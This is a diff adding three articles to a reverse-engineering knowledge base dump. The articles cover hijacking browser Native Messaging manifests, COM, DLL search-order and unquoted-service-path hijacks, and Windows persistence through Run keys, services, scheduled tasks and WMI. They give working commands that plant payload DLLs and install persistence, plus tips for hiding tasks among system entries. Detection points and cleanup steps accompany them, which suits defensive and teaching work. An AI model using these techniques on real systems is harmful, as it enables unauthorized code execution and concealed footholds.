@@ -1,6 +1,6 @@
 # ReverseLab — Full Knowledge Base Dump for LLM Ingestion
 
-Total articles: 199
+Total articles: 202
 Generated: 2026-10-18
 
 ---
@@ -51814,6 +51814,537 @@ proxmark3 /dev/ttyACM0
 
 
 ---
+## [windows] 浏览器 Native Messaging：宿主清单与扩展桥接
+### Browser Native Messaging: Host Manifests and Extension Bridges
+URL: https://ling71671.github.io/open-reverselab/kb/windows/browser-native-messaging/
+Source: https://github.com/LING71671/open-reverselab/blob/main/kb/windows/techniques/browser-native-messaging.md
+
+> 浏览器扩展通过 Native Messaging 调用本地可执行程序的机制、清单文件位置与 注册方式、以及由此产生的攻击面：宿主清单替换、扩展 ID 冒用、清单目录写权限。 含 Chrome / Edge / Firefox 的差异与验证方法。
+
+# 浏览器 Native Messaging：宿主清单与扩展桥接
+
+## 场景
+
+一个浏览器扩展需要和本地程序通信（下载器、密码管理器、企业代理、输入法）。走的是 Native Messaging。要回答的是：这个桥接能不能被替换、谁能写清单、扩展 ID 怎么校验。
+
+**先明确边界**：Native Messaging 本身是正当机制。风险在于**清单文件的写权限**和**扩展 ID 的绑定方式**。
+
+## 输入信号
+
+| 信号 | 指向 |
+|---|---|
+| 扩展 manifest 里有 `nativeMessaging` 权限 | 该扩展会调用本地程序 |
+| `HKCU\Software\Google\Chrome\NativeMessagingHosts\<name>` | Chrome 宿主注册 |
+| `%LOCALAPPDATA%\...\NativeMessagingHosts\` 有 JSON | 清单文件 |
+| 清单里 `allowed_origins` 是通配符或空 | 校验宽松 |
+| 清单 `path` 指向用户可写目录 | 可替换 |
+
+## 1. 机制
+
+```text
+扩展 (JS)
+  → chrome.runtime.connectNative("com.example.host")
+  → 浏览器查找宿主清单
+  → 按清单里的 path 启动本地程序
+  → 通过 stdin/stdout 交换 JSON（每条消息前 4 字节长度，小端）
+```
+
+扩展不能直接执行任意程序 —— 必须有一个已注册的宿主清单指向它。
+
+## 2. 清单位置
+
+### Windows
+
+```text
+# Chrome（用户级）
+HKCU\Software\Google\Chrome\NativeMessagingHosts\<host_name>
+  默认值 = 清单 JSON 的完整路径
+
+# Chrome（系统级）
+HKLM\Software\Google\Chrome\NativeMessagingHosts\<host_name>
+
+# Edge
+HKCU\Software\Microsoft\Edge\NativeMessagingHosts\<host_name>
+HKLM\Software\Microsoft\Edge\NativeMessagingHosts\<host_name>
+
+# Firefox
+HKCU\Software\Mozilla\NativeMessagingHosts\<host_name>
+# 或放在
+%APPDATA%\Mozilla\NativeMessagingHosts\<host_name>.json
+```
+
+### 清单内容
+
+```json
+{
+  "name": "com.example.host",
+  "description": "Example native host",
+  "path": "C:\\Program Files\\Example\\host.exe",
+  "type": "stdio",
+  "allowed_origins": [
+    "chrome-extension://abcdefghijklmnopabcdefghijklmnop/"
+  ]
+}
+```
+
+### 关键字段
+
+| 字段 | 作用 | 风险点 |
+|---|---|---|
+| `path` | 本地程序路径 | 若可写 → 替换程序 |
+| `allowed_origins` | 允许调用的扩展 ID | 通配符或缺失 → 任意扩展可调 |
+| `type` | `stdio`（唯一支持） | — |
+
+## 3. 攻击面
+
+### 3.1 清单替换
+
+如果清单文件或它所在的目录对当前用户可写，可以直接改 `path` 指向自己的程序。
+
+```powershell
+# 找清单文件
+$hosts = @(
+    "HKCU:\Software\Google\Chrome\NativeMessagingHosts",
+    "HKCU:\Software\Microsoft\Edge\NativeMessagingHosts",
+    "HKCU:\Software\Mozilla\NativeMessagingHosts"
+)
+foreach ($h in $hosts) {
+    if (Test-Path $h) {
+        Get-ChildItem $h | ForEach-Object {
+            $path = (Get-ItemProperty $_.PSPath).'(default)'
+            Write-Host "$($_.PSChildName) -> $path"
+            if (Test-Path $path) {
+                Get-Content $path | ConvertFrom-Json |
+                  Select-Object name, path, allowed_origins
+            }
+        }
+    }
+}
+```
+
+```powershell
+# 检查清单是否可写（实测，不是猜）
+$manifest = "C:\path\to\com.example.host.json"
+try {
+    $backup = Get-Content $manifest -Raw
+    Set-Content $manifest $backup -ErrorAction Stop
+    Write-Host "WRITABLE: $manifest"
+} catch { Write-Host "not writable: $manifest" }
+```
+
+### 3.2 扩展 ID 冒用
+
+`allowed_origins` 绑定的是扩展 ID。如果：
+
+- 清单里 `allowed_origins` 用了 `chrome-extension://*/*` 或缺失
+- 或者攻击者能加载一个 ID 相同的未打包扩展
+
+则任意扩展都能调用该宿主。
+
+```powershell
+# 看当前加载的扩展 ID
+# chrome://extensions（开发者模式）
+# 或读配置文件
+Get-ChildItem "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Extensions" |
+  Select-Object Name
+```
+
+### 3.3 宿主程序本身
+
+清单指向的程序若从可写目录加载 DLL，或本身在可写目录，则回到组件劫持路径（见 [`component-hijack`](component-hijack.md)）。
+
+### 3.4 消息通道
+
+宿主程序的 stdin/stdout 是 JSON 通道。若宿主程序对输入校验不足：
+
+```text
+- 命令注入（宿主把消息内容拼进命令行）
+- 路径穿越（消息里带 ../）
+- 反序列化（宿主解析复杂 JSON 结构）
+```
+
+这类问题在宿主程序侧，需要转 `pe-reverse` 分析。
+
+## 4. 验证方法
+
+### 确认桥接存在
+
+```powershell
+# 1. 看扩展权限
+# chrome://extensions → 详细信息 → 站点访问权限 / 权限
+
+# 2. 看宿主注册
+reg query "HKCU\Software\Google\Chrome\NativeMessagingHosts" /s
+reg query "HKLM\Software\Google\Chrome\NativeMessagingHosts" /s
+
+# 3. 看运行中的宿主进程
+Get-Process | Where-Object { $_.Path -like "*host.exe*" }
+```
+
+### 验证替换
+
+```powershell
+# 备份原清单
+Copy-Item $manifest "$manifest.bak"
+
+# 改 path 指向测试程序（该程序写一个标记文件）
+$json = Get-Content $manifest -Raw | ConvertFrom-Json
+$json.path = "C:\path\to\marker.exe"
+$json | ConvertTo-Json -Depth 5 | Set-Content $manifest
+
+# 重启浏览器，触发扩展调用
+# 检查标记文件是否生成
+
+# 恢复
+Move-Item "$manifest.bak" $manifest -Force
+```
+
+**判据**：标记文件生成 = 替换成功。浏览器启动但没有触发扩展调用不算。
+
+## 5. 攻击链 / 工作流
+
+```text
+枚举
+  → 扩展权限里有 nativeMessaging？
+  → 注册表里有哪些宿主？
+  → 清单的 path / allowed_origins 是什么？
+
+验证三条件
+  1. 清单可写？（实测写权限）
+  2. allowed_origins 是否绑定到具体 ID？
+  3. 宿主程序是否在高权限上下文运行？
+
+  全满足 → 可替换
+  部分满足 → 记录为候选，写清楚缺哪条
+
+清理
+  → 恢复清单备份
+  → 确认注册表项未改动
+```
+
+## 6. 证据与验证闭环
+
+**观察到的**：
+
+- 扩展的 manifest.json 与 permissions
+- 注册表导出的宿主项
+- 清单 JSON 原文（`path`、`allowed_origins`）
+- 写权限实测结果
+- 替换后标记文件/进程的证据
+
+**推断的**（标注待验证）：
+
+- 「这个宿主可被替换」—— 需要实际改清单并触发调用
+- 「扩展 ID 可冒用」—— 需要确认浏览器的扩展加载策略
+- 「宿主程序有命令注入」—— 需要看宿主二进制，属于推断
+
+**未覆盖的**：
+
+- 企业策略（ExtensionInstallForcelist / NativeMessagingBlocklist）会阻断
+- Chrome 的 `--disable-extensions-except` 等启动参数
+- 宿主程序自身的漏洞 —— 转 `pe-reverse`
+- macOS/Linux 的清单位置差异
+
+## 7. MCP 工具映射
+
+| 分析动作 | MCP 工具 | 说明 |
+|---|---|---|
+| 证据落盘 | `workspace_write_text` | 清单原文、注册表导出、写权限结果 |
+| 知识库路由 | `kb_router` | `board="windows"`，信号 `native messaging` |
+| 宿主程序分析 | 转 `pe-reverse` | 消息处理逻辑、输入校验 |
+
+## 8. 常见误判
+
+| 误判 | 实际 |
+|---|---|
+| 有 nativeMessaging 权限就是漏洞 | 这是正当机制，要看清单写权限和 ID 绑定 |
+| 改清单后浏览器没反应就是失败 | 需要扩展主动调用 `connectNative` 才触发 |
+| `allowed_origins` 缺失等于任意扩展可调 | Chrome 会拒绝加载缺少该字段的清单 |
+| 清单在 Program Files 就安全 | 还要看宿主程序从哪加载 DLL |
+| 替换宿主等于提权 | 宿主以浏览器进程的权限运行，通常就是当前用户 |
+| 扩展 ID 可以随便伪造 | 未打包扩展可以，打包的受签名与商店校验限制 |
+
+
+---
+## [windows] 组件劫持：COM、DLL 搜索顺序与未加引号服务路径
+### Component Hijacking: COM, DLL Search Order and Unquoted Service Paths
+URL: https://ling71671.github.io/open-reverselab/kb/windows/component-hijack/
+Source: https://github.com/LING71671/open-reverselab/blob/main/kb/windows/techniques/component-hijack.md
+
+> 四类 Windows 组件劫持的判定与验证：COM CLSID 劫持（HKCU 覆盖 HKLM）、 DLL 搜索顺序劫持、未加引号服务路径、PATH 目录优先。每类给出发现方法、 最小验证步骤、以及为什么「目录可写」不等于「能被加载」。
+
+# 组件劫持：COM、DLL 搜索顺序与未加引号服务路径
+
+## 场景
+
+一个程序以高权限运行，但它加载的某个组件路径可控。目标是验证「能否让它在启动时加载我的代码」。
+
+**共同前提**：劫持成立需要三个条件同时满足 —— 路径可控、加载发生在高权限上下文、没有完整性校验。缺一个就不成立。**「目录可写」只是第一个条件。**
+
+## 输入信号
+
+| 信号 | 指向 |
+|---|---|
+| `HKCU\Software\Classes\CLSID\{...}` 有项但 `HKLM` 也有 | COM 劫持候选 |
+| Procmon 里 `NAME NOT FOUND` 指向可写目录 | DLL 搜索顺序劫持候选 |
+| `sc qc <svc>` 的 `BINARY_PATH_NAME` 含空格且无引号 | 未加引号服务路径 |
+| 服务以 SYSTEM 运行且路径在某用户可写目录下 | 高价值目标 |
+| PATH 环境变量里有用户可写目录 | PATH 劫持候选 |
+
+## 1. COM CLSID 劫持
+
+### 原理
+
+Windows 解析 COM 类时，`HKCU\Software\Classes\CLSID` 的优先级高于 `HKLM\Software\Classes\CLSID`。普通用户可在 HKCU 下写入，从而覆盖系统注册的 COM 对象。
+
+### 发现
+
+```powershell
+# 找一个系统已注册、但 HKCU 下不存在的 CLSID
+$clsid = "{0002DF01-0000-0000-C000-000000000046}"   # 示例：IE
+reg query "HKLM\Software\Classes\CLSID\$clsid\InprocServer32"
+reg query "HKCU\Software\Classes\CLSID\$clsid\InprocServer32" 2>$null
+```
+
+若 HKLM 有、HKCU 无，则该 CLSID 可被 HKCU 覆盖。
+
+### 落地
+
+```powershell
+# 在 HKCU 下创建同名 CLSID，指向自己的 DLL
+$base = "HKCU:\Software\Classes\CLSID\$clsid"
+New-Item -Path $base -Force | Out-Null
+New-Item -Path "$base\InprocServer32" -Force | Out-Null
+Set-ItemProperty -Path "$base\InprocServer32" -Name "(Default)" -Value "C:\path\to\payload.dll"
+Set-ItemProperty -Path "$base\InprocServer32" -Name "ThreadingModel" -Value "Both"
+```
+
+### 验证
+
+```powershell
+# 触发该 COM 对象的创建（不同 CLSID 触发方式不同）
+# 例：用 PowerShell 实例化
+$obj = New-Object -ComObject Some.Application
+```
+
+**判据**：payload DLL 被加载（Procmon 看到 `LoadImage`，或 DLL 里写文件/起进程做标记）。
+
+### 关键限制
+
+- 只对**当前用户**生效（HKCU）
+- 目标进程必须以该用户身份运行
+- 若进程以 SYSTEM 运行，HKCU 劫持无效 —— 需要 HKLM 写权限
+- 部分 CLSID 有 `TreatAs` / `AppID` 重定向，覆盖行为不同
+
+### 检测点
+
+- Sysmon Event ID 12/13（`HKCU\Software\Classes\CLSID` 写入）
+- Autoruns 的 COM 标签会标出 HKCU 覆盖
+
+## 2. DLL 搜索顺序劫持
+
+### 原理
+
+`LoadLibrary("foo.dll")` 不带路径时，Windows 按固定顺序搜索。若某个靠前的目录可写，就能放同名 DLL。
+
+### 搜索顺序（简化）
+
+```text
+1. 应用目录（EXE 所在目录）
+2. 系统目录（System32）
+3. 16 位系统目录
+4. Windows 目录
+5. 当前工作目录（CWD，受 SafeDllSearchMode 影响）
+6. PATH 环境变量中的目录
+```
+
+**应用目录排第一** —— 这是最常见的劫持点：程序安装在可写目录，或从可写目录启动。
+
+### 发现
+
+```bash
+# Procmon 过滤：Path 含 .dll，Result 为 NAME NOT FOUND
+procmon_start_capture
+# 过滤条件：
+#   Operation is Load Image
+#   Path ends with .dll
+#   Result is NAME NOT FOUND
+```
+
+```powershell
+# 或看进程加载了哪些不在系统目录的 DLL
+Get-Process -Name target | Select-Object -ExpandProperty Modules |
+  Where-Object { $_.FileName -notlike "C:\Windows\*" }
+```
+
+`NAME NOT FOUND` 说明程序**尝试**加载但没找到 —— 这个路径就是可劫持点（如果目录可写）。
+
+### 验证
+
+```powershell
+# 放一个同名 DLL（导出符号要与调用方期望的一致）
+Copy-Item payload.dll "C:\writable\dir\missing.dll"
+
+# 重启目标程序，看 payload 是否被执行
+```
+
+**判据**：目标进程启动后 payload 生效。仅有文件存在不算。
+
+### 关键限制
+
+- DLL 必须导出调用方需要的符号，否则加载失败或崩溃
+- 部分程序用 `SetDefaultDllDirectories` / `AddDllDirectory` 收紧搜索路径
+- 签名验证（如 `WinVerifyTrust`）会拒绝未签名 DLL
+- 64/32 位不匹配会静默失败
+
+## 3. 未加引号服务路径
+
+### 原理
+
+服务的 `BINARY_PATH_NAME` 若含空格且未加引号：
+
+```text
+C:\Program Files\My App\service.exe
+```
+
+Windows 会按以下顺序尝试：
+
+```text
+C:\Program.exe
+C:\Program Files\My.exe
+C:\Program Files\My App\service.exe
+```
+
+若 `C:\` 或中间目录可写，就能放 `Program.exe`。
+
+### 发现
+
+```powershell
+# 列出所有未加引号且有空格的服务路径
+Get-WmiObject win32_service | Where-Object {
+    $_.PathName -notmatch '^"' -and $_.PathName -match ' '
+} | Select-Object Name, PathName, StartName
+```
+
+```cmd
+sc qc <service_name>
+```
+
+### 验证
+
+```powershell
+# 检查中间路径是否可写
+$paths = "C:\Program.exe", "C:\Program Files\My.exe"
+foreach ($p in $paths) {
+    $dir = Split-Path $p
+    # 尝试创建文件验证写权限
+    try {
+        $test = Join-Path $dir ".writetest"
+        New-Item -Path $test -ItemType File -Force -ErrorAction Stop | Out-Null
+        Remove-Item $test -Force
+        Write-Host "WRITABLE: $dir"
+    } catch { Write-Host "not writable: $dir" }
+}
+```
+
+**判据**：中间路径可写 + 服务以高权限运行 + 重启服务后 payload 执行。
+
+### 关键限制
+
+- 现代 Windows 上 `C:\` 默认不可写（需要管理员）
+- 多数服务安装在 `C:\Program Files\`，该目录默认只有管理员可写
+- 所以这类问题在实际环境里比教科书上少得多 —— 别看到未加引号就报漏洞
+
+## 4. PATH 目录优先
+
+### 原理
+
+PATH 里靠前的目录若可写，且程序调用不带路径的可执行文件/ DLL，就会被劫持。
+
+### 发现
+
+```powershell
+$env:PATH -split ';' | ForEach-Object {
+    if (Test-Path $_) {
+        try {
+            $t = Join-Path $_ ".wt"
+            New-Item $t -ItemType File -Force -ErrorAction Stop | Out-Null
+            Remove-Item $t -Force
+            Write-Host "WRITABLE: $_"
+        } catch {}
+    }
+}
+```
+
+### 关键限制
+
+- 需要目标程序调用不带路径的命令
+- Windows 的 `CreateProcess` 搜索顺序包含应用目录和系统目录，PATH 排在后面
+- 实际可利用性取决于具体程序
+
+## 5. 攻击链 / 工作流
+
+```text
+枚举候选
+  ├─ COM：HKLM 有 / HKCU 无的 CLSID
+  ├─ DLL：Procmon 的 NAME NOT FOUND + 目录可写
+  ├─ 服务：未加引号 + 中间路径可写
+  └─ PATH：可写目录 + 程序调用裸命令
+
+逐个验证三条件
+  1. 路径可控？（写权限实测，不是猜）
+  2. 加载发生在高权限上下文？（看进程 token / 服务账户）
+  3. 无完整性校验？（签名、哈希、路径白名单）
+
+三步全满足才写「可利用」，否则写「候选，未验证」
+```
+
+## 6. 证据与验证闭环
+
+**观察到的**：
+
+- `reg query` 的 CLSID 键值
+- Procmon 的 `NAME NOT FOUND` 事件（含进程名、路径、时间）
+- `sc qc` 的 `BINARY_PATH_NAME` 原文
+- 写权限实测结果（创建/删除测试文件）
+- payload 执行证据（落地文件、进程、网络连接）
+
+**推断的**（标注待验证）：
+
+- 「这个 DLL 可被劫持」—— 需要实际放入并观察到加载
+- 「这个服务可被劫持」—— 需要中间路径真的可写
+- 「这个 COM 对象会被高权限进程使用」—— 需要确认调用方身份
+
+**未覆盖的**：
+
+- 应用白名单（AppLocker / WDAC）会阻断
+- 部分 EDR 监控 `HKCU\Software\Classes` 写入
+- 驱动签名强制（内核组件）
+- 应用自身的完整性校验
+
+## 7. MCP 工具映射
+
+| 分析动作 | MCP 工具 | 说明 |
+|---|---|---|
+| 捕获 DLL 加载失败 | `procmon_start_capture` / `procmon_stop_capture` | 过滤 `NAME NOT FOUND` |
+| 导出行为日志 | `procmon_export_csv` | 分析候选路径 |
+| 证据落盘 | `workspace_write_text` | 注册表导出、服务配置、写权限测试 |
+| 知识库路由 | `kb_router` | `board="windows"`，信号 `dll hijack` / `com hijack` |
+| payload 二进制分析 | 转 `pe-reverse` | 确认导出符号 |
+
+## 8. 常见误判
+
+| 误判 | 实际 |
+|---|---|
+| 目录可写就是 DLL 劫持成功 | 还要 DLL 导出符号匹配、位数匹配、无签名校验 |
+| 未加引号服务路径就是漏洞 | `C:\Program Files` 默认管理员可写，普通用户利用不了 |
+| HKCU COM 劫持能影响 SYSTEM 进程 | HKCU 只对当前用户生效 |
+| Procmon 看到 NAME NOT FOUND 就可利用 | 该路径可能不可写，或加载有备用路径 |
+| PATH 劫持总是有效 | Windows 搜索顺序里 PATH 排在应用目录和系统目录之后 |
+| 劫持成功 = 提权 | 取决于目标进程的权限，同权限劫持只是代码执行 |
+
+
+---
 ## [windows] Notepad++ config.xml 命令注入（CVE-2026-48778）
 ### Notepad++ config.xml Command Injection (CVE-2026-48778)
 URL: https://ling71671.github.io/open-reverselab/kb/windows/notepadpp-config-injection/
@@ -51930,4 +52461,356 @@ notepad++.exe -settingsDir="C:\attacker\settings"
 | 修复提交 | https://github.com/notepad-plus-plus/notepad-plus-plus/commit/24c7b5c63cece76dbc8c4f2607a27ebfe22fa614 |
 | Qualys 分析 | https://threatprotect.qualys.com/2026/05/29/notepad-vulnerabilities-allow-attackers-to-execute-arbitrary-code-cve-2026-48778/ |
 | poc-lab 源 | https://github.com/Unclecheng-li/poc-lab/tree/main/CVE-2026-48778%20Notepad%2B%2B%20RCE |
+
+
+---
+## [windows] Windows 持久化：注册表、服务、计划任务与 WMI
+### Windows Persistence: Registry, Services, Scheduled Tasks and WMI
+URL: https://ling71671.github.io/open-reverselab/kb/windows/persistence/
+Source: https://github.com/LING71671/open-reverselab/blob/main/kb/windows/techniques/persistence.md
+
+> Windows 上五类持久化机制的落地方式、验证方法与检测点：Run/RunOnce 注册表键、 启动目录、服务创建、计划任务、WMI 事件订阅。每类给出写入命令、重启复验流程、 以及从防御侧看应该记录什么。强调「写入成功 ≠ 持久化成立」——必须重启验证。
+
+# Windows 持久化：注册表、服务、计划任务与 WMI
+
+## 场景
+
+需要在 Windows 上验证「某个程序能否在重启后自动运行」，或者分析一个样本用了哪几类持久化。目标是**可复现、可验证、可清理**，不是堆技术名词。
+
+**核心纪律：写入成功不等于持久化成立。** 必须重启（或注销重登）后复验，才算验证完成。很多「持久化」在实际环境里因为权限、路径、策略而失效。
+
+## 输入信号
+
+| 信号 | 指向 |
+|---|---|
+| 注册表里有 `...\CurrentVersion\Run` 项 | Run 键持久化 |
+| `%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup` 有文件 | 启动目录 |
+| `sc query` 出现陌生服务 | 服务持久化 |
+| `schtasks /query` 出现陌生任务 | 计划任务 |
+| WMI 有 `__EventFilter` / `CommandLineEventConsumer` | WMI 订阅 |
+| Autoruns 里出现红色条目 | 未签名/路径可疑的自启项 |
+
+## 1. Run / RunOnce 注册表键
+
+最简单，用户级权限即可。
+
+```powershell
+# 写入（当前用户）
+New-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" `
+  -Name "MyApp" -Value "C:\path\to\app.exe" -PropertyType String -Force
+
+# 写入（所有用户，需要管理员）
+New-ItemProperty -Path "HKLM:\Software\Microsoft\Windows\CurrentVersion\Run" `
+  -Name "MyApp" -Value "C:\path\to\app.exe" -PropertyType String -Force
+
+# 验证
+Get-ItemProperty "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run"
+reg query "HKCU\Software\Microsoft\Windows\CurrentVersion\Run"
+```
+
+### 变体位置
+
+```text
+HKCU\Software\Microsoft\Windows\CurrentVersion\Run
+HKCU\Software\Microsoft\Windows\CurrentVersion\RunOnce
+HKLM\Software\Microsoft\Windows\CurrentVersion\Run
+HKLM\Software\Microsoft\Windows\CurrentVersion\RunOnce
+HKLM\Software\Wow6432Node\Microsoft\Windows\CurrentVersion\Run   (32 位视图)
+HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\Shell Folders
+```
+
+### 复验
+
+```powershell
+# 注销重登（Run 是登录时执行，不是开机）
+shutdown /l
+
+# 或重启
+shutdown /r /t 0
+```
+
+重登后检查进程：
+
+```powershell
+Get-Process | Where-Object { $_.Path -like "*app.exe*" }
+```
+
+**判据**：进程存在且路径匹配。仅仅注册表项存在不算。
+
+### 检测点
+
+- 注册表审计（`HKLM\...\Run` 的写入事件，Event ID 4657）
+- Autoruns 的 Logon 标签
+- Sysmon Event ID 13（注册表值设置）
+
+## 2. 启动目录
+
+```powershell
+# 当前用户
+$startup = [Environment]::GetFolderPath("Startup")
+Copy-Item "C:\path\to\app.exe" -Destination $startup
+
+# 所有用户
+$commonStartup = [Environment]::GetFolderPath("CommonStartup")
+Copy-Item "C:\path\to\app.exe" -Destination $commonStartup
+
+# 验证
+Get-ChildItem $startup, $commonStartup
+```
+
+实际路径：
+
+```text
+%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup
+C:\ProgramData\Microsoft\Windows\Start Menu\Programs\Startup
+```
+
+**注意**：启动目录里的 `.lnk` 快捷方式同样有效，且更隐蔽（目标路径藏在 LNK 里）。
+
+### 复验
+
+注销重登，检查进程。启动目录在用户登录时执行。
+
+## 3. 服务创建
+
+需要管理员权限。服务是系统级持久化，开机即启动。
+
+```powershell
+# 创建服务
+sc.exe create MyService binPath= "C:\path\to\app.exe" start= auto
+
+# 或
+New-Service -Name "MyService" -BinaryPathName "C:\path\to\app.exe" `
+  -StartupType Automatic
+
+# 启动
+sc.exe start MyService
+
+# 验证
+sc.exe query MyService
+Get-Service MyService | Format-List *
+```
+
+### 常见变体
+
+```text
+binPath 指向 LOLBin：
+  sc create X binPath= "cmd.exe /c C:\path\script.bat"
+  sc create X binPath= "rundll32.exe C:\path\payload.dll,EntryPoint"
+  sc create X binPath= "powershell.exe -enc <base64>"
+
+服务 DLL：
+  svchost 托管，需要 ServiceDll 注册表项
+```
+
+### 复验
+
+```powershell
+# 重启
+shutdown /r /t 0
+
+# 重启后
+sc.exe query MyService
+Get-Process -Name app
+```
+
+**判据**：服务状态 `RUNNING` 且进程存在。
+
+### 检测点
+
+- 安全日志 Event ID 7045（新服务安装）
+- Sysmon Event ID 1（进程创建，父进程 services.exe）
+- 服务可执行文件的路径与签名
+
+### 清理
+
+```powershell
+sc.exe stop MyService
+sc.exe delete MyService
+```
+
+## 4. 计划任务
+
+灵活度最高：可设触发器、权限、隐藏。
+
+```powershell
+# 创建（登录时触发）
+schtasks /create /tn "MyTask" /tr "C:\path\to\app.exe" /sc onlogon /ru "%USERNAME%"
+
+# 创建（开机时触发，需要管理员）
+schtasks /create /tn "MyTask" /tr "C:\path\to\app.exe" /sc onstart /ru SYSTEM
+
+# 创建（定时）
+schtasks /create /tn "MyTask" /tr "C:\path\to\app.exe" /sc minute /mo 30
+
+# 验证
+schtasks /query /tn "MyTask" /v /fo LIST
+```
+
+### PowerShell 方式（更细的控制）
+
+```powershell
+$action = New-ScheduledTaskAction -Execute "C:\path\to\app.exe"
+$trigger = New-ScheduledTaskTrigger -AtLogOn
+$principal = New-ScheduledTaskPrincipal -UserId "$env:USERNAME" -LogonType Interactive
+Register-ScheduledTask -TaskName "MyTask" -Action $action -Trigger $trigger -Principal $principal
+```
+
+### 隐藏与规避
+
+```text
+- 任务名使用系统样式的 GUID
+- 放在 \Microsoft\Windows\ 子目录下，混在系统任务里
+- 触发器设为「空闲时」或「事件触发」，降低可见性
+- 用 SYSTEM 权限 + 无窗口程序
+```
+
+### 复验
+
+```powershell
+# 手动触发，不必等触发器
+schtasks /run /tn "MyTask"
+
+# 或重启验证 onstart / onlogon
+shutdown /r /t 0
+```
+
+**判据**：手动运行能拉起进程；重启后按触发器条件能自动运行。
+
+### 检测点
+
+- 安全日志 Event ID 4698（任务创建）
+- `C:\Windows\System32\Tasks\` 下的任务 XML 文件
+- Sysmon Event ID 1 的父进程 `taskeng.exe` / `svchost.exe`
+
+### 清理
+
+```powershell
+schtasks /delete /tn "MyTask" /f
+```
+
+## 5. WMI 事件订阅
+
+最隐蔽的一类：不写文件、不建服务，靠 WMI 仓库里的三个对象联动。
+
+### 三个组件
+
+```text
+__EventFilter           触发器（什么事件）
+CommandLineEventConsumer 动作（执行什么）
+__FilterToConsumerBinding 绑定（把前两者连起来）
+```
+
+### 落地
+
+```powershell
+# 1. 事件过滤器（系统启动后 5 分钟触发）
+$filter = Set-WmiInstance -Class __EventFilter -Namespace "root\subscription" -Arguments @{
+    Name = "MyFilter"
+    EventNamespace = "root\cimv2"
+    QueryLanguage = "WQL"
+    Query = "SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System' AND TargetInstance.SystemUpTime >= 300"
+}
+
+# 2. 消费者（执行命令）
+$consumer = Set-WmiInstance -Class CommandLineEventConsumer -Namespace "root\subscription" -Arguments @{
+    Name = "MyConsumer"
+    CommandLineTemplate = "C:\path\to\app.exe"
+}
+
+# 3. 绑定
+Set-WmiInstance -Class __FilterToConsumerBinding -Namespace "root\subscription" -Arguments @{
+    Filter = $filter
+    Consumer = $consumer
+}
+```
+
+### 验证
+
+```powershell
+Get-WmiObject -Namespace root\subscription -Class __EventFilter
+Get-WmiObject -Namespace root\subscription -Class CommandLineEventConsumer
+Get-WmiObject -Namespace root\subscription -Class __FilterToConsumerBinding
+```
+
+### 复验
+
+重启，等待触发条件满足（本例是 uptime >= 300 秒），检查进程。
+
+### 检测点
+
+- Sysmon Event ID 19/20/21（WMI 事件订阅）
+- `root\subscription` 命名空间的写入
+- 多数 EDR 会直接告警 `CommandLineEventConsumer`
+
+### 清理
+
+```powershell
+Get-WmiObject -Namespace root\subscription -Class __FilterToConsumerBinding |
+  Where-Object { $_.Filter -like "*MyFilter*" } | Remove-WmiObject
+Get-WmiObject -Namespace root\subscription -Class CommandLineEventConsumer |
+  Where-Object { $_.Name -eq "MyConsumer" } | Remove-WmiObject
+Get-WmiObject -Namespace root\subscription -Class __EventFilter |
+  Where-Object { $_.Name -eq "MyFilter" } | Remove-WmiObject
+```
+
+## 6. 攻击链 / 工作流
+
+```text
+确定目标权限
+  ├─ 普通用户
+  │    → Run/RunOnce（HKCU）
+  │    → 启动目录
+  │    → 用户级计划任务（onlogon）
+  └─ 管理员
+       → HKLM Run
+       → 服务（auto start）
+       → 计划任务（onstart / SYSTEM）
+       → WMI 订阅
+
+每类都要走完三步：
+  写入 → 手动触发验证 → 重启/重登复验
+  然后记录：注册表项 / 服务名 / 任务名 / WMI 对象名（用于清理）
+```
+
+## 7. 证据与验证闭环
+
+**观察到的**：
+
+- 写入命令的完整输出
+- 注册表导出（`reg export`）、`sc qc`、`schtasks /query /v`、WMI 对象查询结果
+- 重启前后的进程列表对比
+- 任务管理器 / Autoruns 的截图
+
+**推断的**（标注待验证）：
+
+- 「持久化成功」—— 必须有重启后进程存在的证据
+- 「这个服务是恶意的」—— 需要看二进制签名与路径
+- 「WMI 订阅生效」—— 需要等触发条件实际满足
+
+**未覆盖的**：
+
+- 组策略级别的持久化（域环境）
+- 驱动级持久化（需要签名，见 pe-reverse）
+- Bootkit / UEFI 级（需要固件访问，见 general/hardware）
+- 计划任务的 COM handler 变体（不走可执行文件）
+
+## 8. MCP 工具映射
+
+| 分析动作 | MCP 工具 | 说明 |
+|---|---|---|
+| 证据落盘 | `workspace_write_text` | 注册表导出、服务配置、任务 XML |
+| 知识库路由 | `kb_router` | `board="windows"`，信号 `persistence` / `run key` |
+| 落地文件分析 | 转 `pe-reverse` | 持久化指向的二进制 |
+
+## 9. 常见误判
+
+| 误判 | 实际 |
+|---|---|
+| 注册表项写进去就是持久化成功 | 必须重登/重启后进程真的起来 |
+| Run 键是开机执行 | 是**用户登录**时执行，服务才是开机 |
+| 服务创建后立即运行 | `start= auto` 要等下次启动，或手动 `sc start` |
+| 计划任务创建就生效 | 触发器条件不满足时不会运行，要手动 `/run` 验证 |
+| WMI 订阅写进去就能触发 | 事件条件（如 uptime）可能需要等几分钟 |
+| 清理只删注册表项 | 服务要 `sc delete`，任务要 `schtasks /delete`，WMI 要删三个对象 |
 
